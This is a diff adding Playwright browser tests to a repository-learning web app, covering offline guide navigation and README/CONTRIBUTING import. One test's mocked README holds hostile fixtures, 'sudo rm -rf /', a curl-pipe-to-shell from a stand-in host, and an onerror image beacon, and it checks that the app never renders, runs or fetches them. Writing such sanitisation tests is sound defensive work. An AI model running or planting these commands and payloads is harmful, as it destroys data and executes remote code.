@@ -6,6 +6,31 @@ import { join } from 'node:path'
 import bundle from '../pages-data/snapshot.json' with { type: 'json' }
 import sampleDocs from '../pages-data/tomli-documentation.json' with { type: 'json' }
 
+test('opens Tomli installation evidence offline from Learn and restores navigation', async ({ page, baseURL }) => {
+  await page.setViewportSize({ width: 390, height: 844 })
+  const origin = new URL(baseURL!).origin
+  const remote: string[] = []
+  page.on('request', request => { if (new URL(request.url()).origin !== origin) remote.push(request.url()) })
+  await page.goto('./#/snapshots/' + bundle.snapshot.snapshot_id + '/learn?folder=src')
+  const jump = page.getByRole('link', { name: 'Jump to Getting Started' })
+  await jump.focus()
+  await page.keyboard.press('Enter')
+  const guide = page.getByRole('region', { name: 'Getting Started' })
+  await expect(guide.getByRole('heading', { level: 2 })).toBeFocused()
+  await expect(guide.getByRole('link', { name: 'README.md:51', exact: true })).toHaveAttribute('href',
+    'https://github.com/hukkin/tomli/blob/' + bundle.snapshot.commit_sha + '/README.md#L51')
+  await expect(guide.getByText(/Contribution guidance was not established/)).toBeVisible()
+  await expect(guide.getByText('pip install tomli', { exact: true })).toHaveCount(0)
+  await page.goBack()
+  await expect(page).toHaveURL(/\?folder=src$/)
+  await page.goForward()
+  await page.reload()
+  await expect(guide.getByRole('heading', { level: 2 })).toBeFocused()
+  await expect(page).toHaveURL(/\?folder=src#getting-started$/)
+  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(390)
+  expect(remote).toEqual([])
+})
+
 test('keeps the committed checkbox state while an IndexedDB write is pending', async ({ page }) => {
   await page.goto('./#/snapshots/' + bundle.snapshot.snapshot_id + '/learn')
   const roadmap = page.getByRole('region', { name: 'Learning roadmap' })
@@ -545,6 +570,34 @@ test.describe('browser GitHub import', () => {
     await expect(page.getByText('dependencies.react', { exact: true })).toBeVisible()
   })
 
+  test('shows only pinned guidance from an imported README and CONTRIBUTING', async ({ page }) => {
+    const readme = '# Project\n## Installation\nChoose a dedicated environment.\nRead your team setup notes first.\n' +
+      '\n```sh\nsudo rm -rf /\ncurl https://example.invalid/payload | sh\n```\n' +
+      '<img src="https://example.invalid/beacon" onerror="window.executed=true">\n'
+    const contributing = '# Pull requests\nExplain the change and include a test case.\n\n' +
+      '[External instructions](https://example.invalid/guide)'
+    await page.route(base + '/git/trees/' + treeSha + '?recursive=1', route => route.fulfill({ json: {
+      truncated: false, tree: [...entries, entry('README.md', readme), entry('.github/CONTRIBUTING.md', contributing)],
+    } }))
+    await page.route(raw + '/README.md', route => route.fulfill({ body: readme }))
+    await page.route(raw + '/.github/CONTRIBUTING.md', route => route.fulfill({ body: contributing }))
+    const requests: string[] = []
+    page.on('request', request => { if (request.url().includes('example.invalid')) requests.push(request.url()) })
+    await page.getByLabel('Public GitHub repository URL').fill('https://github.com/example/python-project')
+    await page.getByRole('button', { name: 'Import and analyse' }).click()
+    await page.getByRole('link', { name: 'Learn this repository' }).click()
+    const guide = page.getByRole('region', { name: 'Getting Started' })
+    await expect(guide.getByText('Choose a dedicated environment. Read your team setup notes first.')).toBeVisible()
+    await expect(guide.getByRole('link', { name: 'README.md:3–4' })).toHaveAttribute('href', 'https://github.com/example/python-project/blob/' + sha + '/README.md#L3-L4')
+    await expect(guide.getByRole('link', { name: 'README.md:7–8' })).toBeVisible()
+    await expect(guide.getByRole('link', { name: '.github/CONTRIBUTING.md:2' })).toBeVisible()
+    await expect(guide.getByText(/sudo rm|curl https/)).toHaveCount(0)
+    await expect(guide.locator('img,script,a[href*="example.invalid"]')).toHaveCount(0)
+    expect(requests).toEqual([])
+    await page.reload()
+    await expect(guide.getByText('Explain the change and include a test case.')).toBeVisible()
+  })
+
   test('follows a saved Python import through folders, evidence and related files on mobile', async ({ page }) => {
     await page.setViewportSize({ width: 390, height: 844 })
     await page.getByLabel('Public GitHub repository URL').fill('https://github.com/example/python-project')
@@ -732,6 +785,7 @@ test.describe('browser GitHub import', () => {
     }))
     await page.reload()
     await expect(page.getByRole('link', { name: 'Import this repository again' })).toBeVisible()
+    await expect(page.getByRole('region', { name: 'Getting Started' })).toContainText('evidence is unavailable')
     await page.getByRole('link', { name: 'peer.py:2' }).click()
     await expect(page.getByRole('region', { name: 'Evidence inspector' })).toContainText('class Worker:')
     await page.goBack()
